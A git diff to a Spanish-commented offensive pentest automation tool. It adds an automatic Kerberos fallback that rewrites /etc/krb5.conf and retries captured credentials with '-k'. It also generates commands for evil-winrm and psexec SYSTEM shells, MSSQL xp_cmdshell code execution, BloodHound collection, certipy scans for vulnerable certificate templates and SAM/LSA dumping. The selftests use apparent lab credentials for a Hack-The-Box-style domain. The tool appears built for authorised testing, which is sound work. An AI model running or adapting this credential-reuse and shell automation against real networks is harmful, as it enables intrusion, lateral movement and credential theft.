@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.28.2"
+__version__ = "2.29.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -1482,11 +1482,14 @@ def _loot_reuse_cmd(user, secret, ip, is_hash=False, note="credencial saqueada")
             f"   # {note}: reutilízala aquí y en el rango (añade -d DOMINIO, o --local-auth si es cuenta local)")
 
 
-def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None):
+def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False):
     """Comando CONCRETO para USAR una credencial VÁLIDA ya confirmada, según el protocolo `np`.
     Es el paso que quick_wins debe enseñar junto al hallazgo 'credencial válida/aportada/del
     spray', en vez de los primeros-N del pool (que mezclan pasos de otros hallazgos). Respeta
-    --hide-secrets vía _sec_disp/_url_sec. Puro → testeable sin red."""
+    --hide-secrets vía _sec_disp/_url_sec. `use_krb`: la credencial solo autenticó por Kerberos
+    (NTLM restringido en el DC, ver _kerberos_fallback) — evil-winrm no soporta Kerberos
+    limpiamente, así que WinRM cae a 'nxc winrm … -k' (enumeración) en vez de shell interactiva;
+    el resto de protocolos de _NTLM_RESTRICTED_PROTOS añaden '-k'. Puro → testeable sin red."""
     u = user or "USER"
     uq = shlex.quote(u)
     sec = _sec_disp(secret, is_hash=is_hash)        # para '-p' / '-H' con máscara
@@ -1494,8 +1497,15 @@ def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None):
     np = (np or "").lower()
     if np == "winrm":
         auth = f"-H {hv}" if is_hash else f"-p {sec}"
+        if use_krb:
+            return (f"nxc winrm {ip} -u {uq} {auth} -k   # evil-winrm no soporta Kerberos limpiamente; "
+                    "esto confirma el acceso por WinRM (NTLM restringido en el DC)")
         return f"evil-winrm -i {ip} -u {uq} {auth}   # shell interactiva por WinRM con la credencial confirmada"
     if np == "smb":
+        if use_krb:
+            auth = f"-H {hv}" if is_hash else f"-p {sec}"
+            return (f"nxc smb {ip} -u {uq} {auth} -k --shares   # impacket-psexec con '-k' necesita el "
+                    "FQDN del DC en el SPN; nxc -k ya usa el krb5.conf propio — confirma acceso/shares por SMB")
         if is_hash:
             return f"impacket-psexec -hashes :{hv} {uq}@{ip}   # shell SYSTEM si la cuenta es admin local (si no, wmiexec/smbexec o enum con nxc)"
         return f"impacket-psexec {uq}:{_url_sec(secret)}@{ip}   # shell SYSTEM si es admin local; si no, 'nxc smb {ip} -u {u} -p … --shares --users'"
@@ -1506,6 +1516,9 @@ def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None):
     if np == "ftp":
         return f"ftp {ip}" + (f" {port}" if port and port != 21 else "") + f"   # login {u}: revisa/descarga ficheros (get), y prueba subida (put) si el server lo permite"
     if np == "mssql":
+        if use_krb:
+            return (f"impacket-mssqlclient -k {uq}@{ip}" + (f" -port {port}" if port and port != 1433 else "")
+                    + "   # Kerberos (NTLM restringido en el DC) — pide el TGT con la MISMA contraseña, usa el krb5.conf propio")
         return f"impacket-mssqlclient {uq}:{_url_sec(secret)}@{ip}" + (f" -port {port}" if port and port != 1433 else "") + "   # -> enable_xp_cmdshell; xp_cmdshell 'whoami' (RCE si eres sysadmin)"
     if np == "mysql":
         return f"mysql -h {ip}" + (f" -P {port}" if port and port != 3306 else "") + f" -u {uq} -p   # SHOW DATABASES; según secure_file_priv: LOAD_FILE()/INTO OUTFILE"
@@ -1513,7 +1526,8 @@ def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None):
         return f"psql 'host={ip} user={u}" + (f" port={port}" if port and port != 5432 else "") + "'   # \\l lista bases; si eres superuser: COPY ... FROM PROGRAM → RCE"
     if np == "ldap":
         auth = f"-H {hv}" if is_hash else f"-p {sec}"
-        return f"nxc ldap {ip} -u {uq} {auth} --bloodhound -c All --dns-server {ip}   # recoge BloodHound con la credencial para mapear caminos a DA"
+        krb = " -k" if use_krb else ""
+        return f"nxc ldap {ip} -u {uq} {auth}{krb} --bloodhound -c All --dns-server {ip}   # recoge BloodHound con la credencial para mapear caminos a DA"
     if np in ("vnc", "telnet", "rlogin"):
         return f"{'vncviewer' if np == 'vnc' else np} {ip}" + (f" {port}" if port else "") + "   # conecta con la credencial confirmada"
     # genérico (protocolo sin forma dedicada): deja claro el par y el servicio
@@ -3232,6 +3246,118 @@ def _nxc_kerberos_retry_cmd(nxc, np, ip, user, secret, is_hash, domain):
         "KRB5EOF\n"
         f"&& sudo ntpdate {ip}\n"
         f"&& {nxc} {np} {ip} -u {shlex.quote(user)} {auth} -k")
+
+
+def _krb5_conf_content(domain, ip):
+    """Texto completo de /etc/krb5.conf para autenticar por Kerberos contra `domain` SIN DNS:
+    kdc/admin_server = la IP del DC directamente (MIT krb5 acepta un literal de IP ahí) — evita
+    depender de que el FQDN del DC ya esté en /etc/hosts, que en este punto del run puede no
+    estar poblado todavía (maybe_add_hosts corre más tarde, ver run_one). Con
+    dns_lookup_realm/dns_lookup_kdc=false, nxc/impacket usan ESTE fichero tal cual, sin
+    intentar resolver nada por DNS. Puro → testeable sin red ni disco."""
+    realm = domain.upper()
+    return (
+        f"[libdefaults]\n    default_realm = {realm}\n    dns_lookup_realm = false\n"
+        "    dns_lookup_kdc = false\n\n"
+        f"[realms]\n    {realm} = {{\n        kdc = {ip}\n        admin_server = {ip}\n    }}\n\n"
+        f"[domain_realm]\n    .{domain} = {realm}\n    {domain} = {realm}\n"
+    )
+
+
+# (ip, domain) → True/False ya intentado en ESTE proceso: _kerberos_fallback puede llamar a
+# maybe_setup_krb5 una vez por SMB, otra por LDAP, otra por WinRM… para la MISMA credencial del
+# MISMO objetivo — sin esta caché se reescribiría (con un backup de más cada vez) /etc/krb5.conf
+# por cada protocolo en vez de una sola vez.
+_KRB5_SETUP_CACHE: dict = {}
+
+
+def maybe_setup_krb5(res, ip, domain):
+    """Escribe /etc/krb5.conf SOLO, para que un reintento con '-k' tras STATUS_NOT_SUPPORTED (ver
+    _ntlm_restricted_indeterminate) funcione sin que el operador tenga que tocar nada — pedido en
+    vivo ("que palantir haga todo solo"). Si el fichero YA tiene contenido (de otro
+    engagement/realm), se hace una COPIA DE SEGURIDAD antes de sobrescribir: a diferencia de
+    /etc/hosts (maybe_add_hosts, que solo AÑADE una línea y convive con cualquier otro
+    contenido), un krb5.conf con '[realms]' duplicado no es válido (secciones repetidas dan
+    comportamiento ambiguo) — aquí la única opción segura es sobrescribir-con-backup, no
+    fusionar. Mismo patrón NO interactivo que _try_clock_sync (ntpdate): 'sudo -n' si no es
+    root — si no hay sudo cacheado, falla al instante, nunca se queda el escaneo colgado
+    esperando una contraseña que nadie va a teclear. Devuelve True si al terminar el fichero
+    queda en el estado que hace falta para que '-k' funcione."""
+    if not domain:
+        return False
+    key = (ip, domain)
+    if key in _KRB5_SETUP_CACHE:
+        return _KRB5_SETUP_CACHE[key]
+    path = Path("/etc/krb5.conf")
+    content = _krb5_conf_content(domain, ip)
+    try:
+        existing = path.read_text() if path.exists() else ""
+    except OSError:
+        _KRB5_SETUP_CACHE[key] = False
+        return False
+    if existing.strip() == content.strip():
+        _KRB5_SETUP_CACHE[key] = True   # ya está exactamente como lo dejaríamos (reintento de otra credencial/protocolo)
+        return True
+    if existing.strip():
+        ts = time.strftime("%Y%m%d-%H%M%S")
+        bak = Path(f"/etc/krb5.conf.palantir-bak.{ts}")
+        cp_cmd = ["cp", "-p", str(path), str(bak)] if is_root() else ["sudo", "-n", "cp", "-p", str(path), str(bak)]
+        rc, out = run_capture(cp_cmd, timeout=10)
+        _step(res, " ".join(cp_cmd), rc == 0, out,
+              note="copia de seguridad de /etc/krb5.conf ANTES de sobrescribirlo (ya tenía contenido de otro realm/engagement)")
+        if rc != 0:
+            res["next"].append(
+                "sudo cp -p /etc/krb5.conf /etc/krb5.conf.bak   # tu /etc/krb5.conf ya tiene contenido y no pude "
+                "copiarlo solo (¿sin sudo cacheado? 'sudo -v' antes de relanzar) — hazlo a mano y reintenta la "
+                "credencial con '-k'")
+            _KRB5_SETUP_CACHE[key] = False
+            return False
+        res["findings"].append(("info", f"/etc/krb5.conf tenía contenido de otro realm — copia de seguridad en {bak}"))
+    write_cmd = ["tee", str(path)] if is_root() else ["sudo", "-n", "tee", str(path)]
+    rc, out = run_capture(write_cmd, timeout=10, input_text=content)
+    ok = rc == 0
+    _step(res, f"{' '.join(write_cmd)} <<KRB5CONF   (realm {domain.upper()}, kdc={ip})", ok, out,
+          note="escribe /etc/krb5.conf solo para que el reintento por Kerberos funcione sin tocar nada a mano")
+    if not ok:
+        res["next"].append(
+            f"sudo tee /etc/krb5.conf > /dev/null <<KRB5EOF\n{content}KRB5EOF   # no pude escribirlo solo "
+            "(¿sin sudo cacheado?) — hazlo a mano y reintenta la credencial con '-k'")
+    _KRB5_SETUP_CACHE[key] = ok
+    return ok
+
+
+def _kerberos_fallback(res, nxc, np, ip, user, secret, is_hash, domain, local_auth):
+    """Tras un STATUS_NOT_SUPPORTED (ver _ntlm_restricted_indeterminate): arregla el problema
+    SOLO en el momento, sin que el operador tenga que relanzar nada. 1) krb5.conf
+    (maybe_setup_krb5, con backup si ya tenía contenido de otro realm); 2) reintenta la MISMA
+    credencial añadiendo '-k'. Si autentica, el DC entero tiene NTLM restringido (no solo esta
+    llamada) — el llamante debe entonces pasar use_krb=True a la enumeración que siga
+    (_creds_enum) para que TODA la enumeración de esa credencial use Kerberos, no solo este
+    login. `local_auth`/sin dominio: Kerberos no aplica (una cuenta local no pasa por el KDC
+    del dominio) y se deja el camino de siempre. Devuelve (ok, pwn, out); (False, False, "")
+    si no se pudo arreglar — el llamante cae entonces al next-step manual de
+    _nxc_kerberos_retry_cmd, igual que antes de que esta función existiera."""
+    if local_auth or not domain:
+        return False, False, ""
+    if not maybe_setup_krb5(res, ip, domain):
+        return False, False, ""
+    auth = ["-H", secret] if is_hash else ["-p", secret]
+    cmd = [nxc, np, ip, "-u", user] + auth + ["-k"]
+    rc, out = _run_capture_retry(cmd, timeout=40, quiet=True)
+    out = out or ""
+    ok = _nxc_login_ok(out)
+    pwn = bool(re.search(r"\(Pwn3d!\)", out))
+    shown_sec = ("-H " if is_hash else "-p ") + _sec_disp(secret, is_hash)
+    shown = f"{nxc} {np} {ip} -u {shlex.quote(user)} {shown_sec} -k"
+    _step(res, shown, ok or pwn, _mask_out(out, secret),
+          note="reintento automático por Kerberos tras STATUS_NOT_SUPPORTED (krb5.conf propio + '-k')")
+    if ok or pwn:
+        res["findings"].append(("alta",
+            f"{np.upper()}: STATUS_NOT_SUPPORTED con NTLM, pero «{user}» SÍ es una credencial VÁLIDA por "
+            "Kerberos — arreglado solo (krb5.conf propio + reintento con '-k'; NTLM restringido/deshabilitado "
+            "en el DC, GPO 'Network security: Restrict NTLM'). El resto de la enumeración con esta credencial "
+            "sigue por Kerberos."))
+    return ok, pwn, out
 
 
 def _nxc_has_data(out):
@@ -14714,7 +14840,8 @@ def _parse_adidnsdump_csv(text):
     return rows
 
 
-def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, dp, base, seen=None, domain=None):
+def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, dp, base, seen=None, domain=None,
+                 use_krb=False):
     """Fase 5d — enumeración de SOLO LECTURA por SMB/LDAP USANDO la credencial aportada que
     ACABA de validar (no null/guest): es justo lo que el operador espera al dar -u/-p/-H, y
     lo que faltaba (antes la credencial solo se probaba como login y la enum iba como sesión
@@ -14734,7 +14861,10 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
     ver _fill_domain_placeholder).
     `seen`: set compartido con la llamada hermana del otro protocolo (ver provided_creds_check)
     para que _surface_ad_enum deduplique ENTRE SMB y LDAP aunque ahora cada uno tenga su propio
-    `res` (antes de separarlos por protocolo, un único `res` compartido bastaba)."""
+    `res` (antes de separarlos por protocolo, un único `res` compartido bastaba).
+    `use_krb`: la credencial solo autenticó por Kerberos (NTLM restringido en el DC, ver
+    _kerberos_fallback) — todas las llamadas nxc de aquí (vía el closure A()) y la de
+    'certipy find' añaden '-k' para seguir autenticando por Kerberos en vez de NTLM."""
     import tempfile
     _scope = "dominio" if is_dc else "locales"
     _steps_preview = {
@@ -14766,13 +14896,16 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
             a += ["-d", domain]
         if port and dp and port != dp:
             a += ["--port", str(port)]
+        if use_krb:
+            a.append("-k")
         return a
 
     la = " --local-auth" if use_la else ""
     dm = f" -d {domain}" if (domain and not use_la and np in _PWN_IS_ADMIN) else ""
     pt = f" --port {port}" if (port and dp and port != dp) else ""
+    kb = " -k" if use_krb else ""
     shown_sec = ("-H " if is_hash else "-p ") + _sec_disp(secret)
-    shown_auth = f"-u {shlex.quote(u)} {shown_sec}{la}{dm}{pt}"
+    shown_auth = f"-u {shlex.quote(u)} {shown_sec}{la}{dm}{pt}{kb}"
 
     def mask(o):
         return _mask_out(o, secret)
@@ -15777,6 +15910,8 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                 # desajuste ejecutado≠mostrado confunde y no es portable. Se alinea con lo mostrado
                 # (':{NT}', LM vacío) para que copiar-pegar y lo ejecutado coincidan.
                 auth_c = ["-hashes", f":{secret}"] if is_hash else ["-p", secret or ""]
+                if use_krb:
+                    auth_c = auth_c + ["-k"]
                 # OJO: a diferencia de nxc, certipy no admite la contraseña por fichero — va
                 # literal en el argv mientras el proceso corre (visible por ps aux/
                 # /proc/<pid>/cmdline durante esos segundos), inevitable con la interfaz de
@@ -15793,7 +15928,8 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                 rc, out = _run_capture_retry(
                     [certipy, "find", "-u", f"{u}@{domain}"] + auth_c +
                     ["-dc-ip", ip, "-ns", ip, "-vulnerable", "-stdout"], timeout=120, quiet=True)
-                cshown = f"certipy find -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -ns {ip} -vulnerable -stdout"
+                cshown = (f"certipy find -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec}"
+                          f"{' -k' if use_krb else ''} -dc-ip {ip} -ns {ip} -vulnerable -stdout")
                 _step(res, cshown, rc == 0, mask(out),
                       note="AD CS: plantillas de certificados vulnerables (ESC1-16) vía LDAP, sin escribir nada")
                 # G1: saca los nombres REALES de CA/plantilla de la salida para rellenar el 'certipy
@@ -16926,13 +17062,22 @@ def _reuse_chain(ip, buckets, proto_meta, res_by_proto, cred_pool, tried, enrich
                         f"xfreerdp /v:{ip} /u:{u} {'/pth:' + _sec_disp(secret, True) if ch else '/p:' + _sec_disp(secret)} "
                         "/sec:rdp /cert:ignore   # verifica a mano: nxc (aardwolf) puede dar un falso negativo "
                         "CredSSP/TLS contra RDP legacy (/sec:rdp fuerza seguridad RDP clásica, sin NLA/CredSSP)")
+                use_krb = False
                 if not (ok or pwn) and not local_auth and _ntlm_restricted_indeterminate(np, safe_out):
-                    res["findings"].append(("media",
-                        f"{np.upper()}: nxc rechazó la credencial reutilizada «{cred_disp}» con STATUS_NOT_SUPPORTED — "
-                        "NO la des por inválida: suele indicar NTLM restringido/deshabilitado en el DC ('Network "
-                        "security: Restrict NTLM'), que solo acepta Kerberos (nxc negocia NTLM por defecto salvo "
-                        "que se pida '-k')."))
-                    res["next"].append(_nxc_kerberos_retry_cmd(nxc, np, ip, u, secret, ch, domain))
+                    # Mismo arreglo automático que provided_creds_check ("que palantir haga todo
+                    # solo"): krb5.conf + reintento con '-k' sin tocar nada a mano; si no se puede
+                    # arreglar, cae al next-step manual de siempre.
+                    _krb_ok, _krb_pwn, _krb_out = _kerberos_fallback(res, nxc, np, ip, u, secret, ch, domain, local_auth)
+                    if _krb_ok or _krb_pwn:
+                        ok, safe_out, use_krb = _krb_ok, _mask_out(_krb_out, secret), True
+                        pwn = _krb_pwn
+                    else:
+                        res["findings"].append(("media",
+                            f"{np.upper()}: nxc rechazó la credencial reutilizada «{cred_disp}» con STATUS_NOT_SUPPORTED — "
+                            "NO la des por inválida: suele indicar NTLM restringido/deshabilitado en el DC ('Network "
+                            "security: Restrict NTLM'), que solo acepta Kerberos (nxc negocia NTLM por defecto salvo "
+                            "que se pida '-k')."))
+                        res["next"].append(_nxc_kerberos_retry_cmd(nxc, np, ip, u, secret, ch, domain))
                 if not (ok or pwn):
                     continue
                 progressed = True
@@ -16944,17 +17089,18 @@ def _reuse_chain(ip, buckets, proto_meta, res_by_proto, cred_pool, tried, enrich
                     # Mismo fix que la rama `elif` de abajo y que provided_creds: el admin (Pwn3d!)
                     # lleva SU comando vinculado (_attach_cmd con ESTA credencial reutilizada), para
                     # que quick_wins no injerte el de otra credencial del mismo protocolo.
-                    _attach_cmd(res, _reusepwn_f, [_cred_use_cmd(np, ip, u, secret, is_hash=ch, port=port)])
+                    _attach_cmd(res, _reusepwn_f, [_cred_use_cmd(np, ip, u, secret, is_hash=ch, port=port, use_krb=use_krb)])
                     if np == "smb":
                         _dump_sam_lsa(res, nxc, ip, u, secret, port, dp, local_auth=local_auth, is_hash=ch, pool=cred_pool,
                                       domain=domain)
                 else:
                     _reusecred_f = f"{np.upper()}: credencial reutilizada VÁLIDA — «{cred_disp}»"
                     res["findings"].append(("alta", _reusecred_f))
-                    _attach_cmd(res, _reusecred_f, [_cred_use_cmd(np, ip, u, secret, is_hash=ch, port=port)])
+                    _attach_cmd(res, _reusecred_f, [_cred_use_cmd(np, ip, u, secret, is_hash=ch, port=port, use_krb=use_krb)])
                 if np in ("smb", "ldap") and np not in enriched:
                     enriched.add(np)
-                    _creds_enum(res, nxc, np, ip, u, secret, ch, local_auth, is_dc, port, dp, base, ad_seen, domain)
+                    _creds_enum(res, nxc, np, ip, u, secret, ch, local_auth, is_dc, port, dp, base, ad_seen, domain,
+                                use_krb=use_krb)
         if not progressed:
             break
 
@@ -17295,13 +17441,23 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                     f"xfreerdp /v:{ip} /u:{u} {xf_auth} /sec:rdp /cert:ignore   # verifica a mano: nxc "
                     "(aardwolf) puede dar un falso negativo CredSSP/TLS contra RDP legacy (/sec:rdp fuerza "
                     "seguridad RDP clásica, sin NLA/CredSSP; FreeRDP sí lo maneja bien)")
+            use_krb = False
             if not ok and not local_auth and _ntlm_restricted_indeterminate(np, out):
-                res["findings"].append(("media",
-                    f"{np.upper()}: nxc rechazó la credencial aportada «{masked}» con STATUS_NOT_SUPPORTED — "
-                    "NO la des por inválida: suele indicar NTLM restringido/deshabilitado en el DC ('Network "
-                    "security: Restrict NTLM'), que solo acepta Kerberos (nxc negocia NTLM por defecto salvo "
-                    "que se pida '-k')."))
-                res["next"].append(_nxc_kerberos_retry_cmd(nxc, np, ip, u, p, is_hash, domain))
+                # Arregla y reintenta SOLO (krb5.conf + '-k'), sin que el operador tenga que
+                # relanzar nada — pedido en vivo ("que palantir haga todo solo"). Si NO se pudo
+                # arreglar (sin dominio, krb5.conf ya tenía contenido y sin backup posible, sin
+                # sudo cacheado, el reintento con '-k' también falla…) cae al next-step manual de
+                # siempre (_nxc_kerberos_retry_cmd).
+                _krb_ok, _krb_pwn, _krb_out = _kerberos_fallback(res, nxc, np, ip, u, p, is_hash, domain, local_auth)
+                if _krb_ok or _krb_pwn:
+                    ok, out, use_krb = _krb_ok, _krb_out, True
+                else:
+                    res["findings"].append(("media",
+                        f"{np.upper()}: nxc rechazó la credencial aportada «{masked}» con STATUS_NOT_SUPPORTED — "
+                        "NO la des por inválida: suele indicar NTLM restringido/deshabilitado en el DC ('Network "
+                        "security: Restrict NTLM'), que solo acepta Kerberos (nxc negocia NTLM por defecto salvo "
+                        "que se pida '-k')."))
+                    res["next"].append(_nxc_kerberos_retry_cmd(nxc, np, ip, u, p, is_hash, domain))
             pwn = bool(re.search(r"\(Pwn3d!\)", out))
             tried.add((u, p, is_hash, np))
             if ok or pwn:   # credencial válida → al pool de retroalimentación
@@ -17317,19 +17473,20 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                 # visto en vivo (tombwatcher): Pwn3d! por WINRM con «john:1234» pero el evil-winrm del
                 # quick win salía con «henry» (la credencial aportada inicial, rellenada en el
                 # footprint anónimo por _fill_cred_placeholder). Igual que la rama `elif ok`.
-                _attach_cmd(res, _provpwn_f, [_cred_use_cmd(np, ip, u, p, is_hash=is_hash, port=port)])
+                _attach_cmd(res, _provpwn_f, [_cred_use_cmd(np, ip, u, p, is_hash=is_hash, port=port, use_krb=use_krb)])
                 if np == "smb":
                     _dump_sam_lsa(res, nxc, ip, u, p, port, dp, local_auth=local_auth, is_hash=is_hash, pool=cred_pool,
                                   domain=domain)
             elif ok:
                 _provcred_f = f"{np.upper()}: credencial aportada válida — «{masked}»"
                 res["findings"].append(("alta", _provcred_f))
-                _attach_cmd(res, _provcred_f, [_cred_use_cmd(np, ip, u, p, is_hash=is_hash, port=port)])
+                _attach_cmd(res, _provcred_f, [_cred_use_cmd(np, ip, u, p, is_hash=is_hash, port=port, use_krb=use_krb)])
             # Credencial VÁLIDA → enumeración de SOLO LECTURA CON ella (shares/usuarios/grupos/
             # roasting), que es justo lo que el operador espera de -u/-p/-H. 1 vez por protocolo.
             if (ok or pwn) and np in ("smb", "ldap") and np not in enriched:
                 enriched.add(np)
-                _creds_enum(res, nxc, np, ip, u, p, is_hash, local_auth, is_dc, port, dp, base, ad_seen, domain)
+                _creds_enum(res, nxc, np, ip, u, p, is_hash, local_auth, is_dc, port, dp, base, ad_seen, domain,
+                            use_krb=use_krb)
             elif (ok or pwn) and np == "mssql" and np not in enriched:   # mysql/postgres: ver _db_cred_test arriba
                 enriched.add(np)   # BD: lista bases/tablas no de sistema (+ impersonación/linked/sysadmin en MSSQL)
                 _db_enum(res, np, ip, port, u, p, base, is_hash=is_hash)
@@ -20926,6 +21083,47 @@ def selftest():
     assert any("/etc/krb5.conf" in n and "smb 10.129.232.130 -u ryan.naylor -p HollowOct31Nyt -k" in n
                for n in _ns_fp["next"])
     assert not any("credencial aportada válida" in t for _s, t in _ns_fp["findings"])
+    # _krb5_conf_content: texto puro de /etc/krb5.conf para el reintento con '-k' — kdc/admin_server
+    # = la IP (no un FQDN, ver docstring: /etc/hosts puede no estar poblado aún en este punto del
+    # run) y dns_lookup_realm/dns_lookup_kdc=false para que nxc/impacket no intenten resolver nada.
+    _k5 = _krb5_conf_content("voleur.htb", "10.129.232.130")
+    assert "default_realm = VOLEUR.HTB" in _k5, _k5
+    assert "kdc = 10.129.232.130" in _k5 and "admin_server = 10.129.232.130" in _k5, _k5
+    assert "dns_lookup_realm = false" in _k5 and "dns_lookup_kdc = false" in _k5, _k5
+    assert ".voleur.htb = VOLEUR.HTB" in _k5 and "voleur.htb = VOLEUR.HTB" in _k5, _k5
+    # provided_creds_check (1-a-1), "que palantir haga todo solo": el MISMO STATUS_NOT_SUPPORTED de
+    # arriba, pero ahora con el arreglo automático (_kerberos_fallback) consiguiendo autenticar por
+    # Kerberos — krb5.conf (maybe_setup_krb5, monkeypatcheada: su propia escritura real a disco NO
+    # se testea aquí, igual que maybe_add_hosts — ver su docstring) + reintento con '-k' con ÉXITO.
+    # Comprueba que use_krb se propaga: (1) el hallazgo de "arreglado solo", (2) el next-step de
+    # _cred_use_cmd para la credencial ya lleva '-k', (3) _creds_enum (vía el closure A()) también
+    # añade '-k' al resto de la enumeración (shares/--users/…), no solo al login.
+    _real_msk = maybe_setup_krb5
+    globals()["nxc_bin"] = lambda: "FAKE_NXC"
+    globals()["maybe_setup_krb5"] = lambda res, ip, domain: True
+
+    def _fake_rc_krb_ok(cmd, timeout=None, **kw):
+        if "-k" in cmd:
+            return 0, "SMB         10.129.232.130  445    DC               [+] voleur.htb\\ryan.naylor:HollowOct31Nyt "
+        return 1, ("SMB         10.129.232.130  445    DC               [-] voleur.htb\\ryan.naylor:HollowOct31Nyt "
+                   "STATUS_NOT_SUPPORTED (The request is not supported.)")
+    globals()["run_capture"] = _fake_rc_krb_ok
+    try:
+        _krbok_res = provided_creds_check("10.129.232.130", [{"port": 445, "name": "microsoft-ds"}],
+                                           [("ryan.naylor", "HollowOct31Nyt")], domain="voleur.htb")
+    finally:
+        globals()["nxc_bin"], globals()["run_capture"] = _real_nxc_bin_ns, _real_rc_ns
+        globals()["maybe_setup_krb5"] = _real_msk
+    _krbok_fp = next(r for r in _krbok_res if r["proto"] == "reuse-smb")
+    assert any(s == "alta" and "arreglado solo" in t and "SÍ es una credencial VÁLIDA por Kerberos" in t
+               for s, t in _krbok_fp["findings"]), _krbok_fp["findings"]
+    assert any("credencial aportada válida" in t for _s, t in _krbok_fp["findings"])
+    assert any("nxc smb 10.129.232.130 -u ryan.naylor -p HollowOct31Nyt -k --shares" in n
+               for n in _krbok_fp["next"]), _krbok_fp["next"]
+    # _creds_enum corrió con use_krb=True → TODAS sus llamadas nxc (closure A()) llevan '-k',
+    # no solo el login que ya lo llevaba.
+    assert any(" -k" in s["cmd"] and "--shares" in s["cmd"] for s in _krbok_fp["steps"]), _krbok_fp["steps"]
+    assert any(" -k" in s["cmd"] and "--pass-pol" in s["cmd"] for s in _krbok_fp["steps"]), _krbok_fp["steps"]
     # #46: _cc_nxc — una credencial REAL por defecto mapeada a guest se anota como guest-mapping
     # (media), NO como 'credencial por defecto válida', y no cuenta como hit.
     globals()["run_capture"] = lambda *a, **kw: (0, "SMB 10.0.0.1 445 WIN [+] WIN\\administrator:Password123 (Guest)")
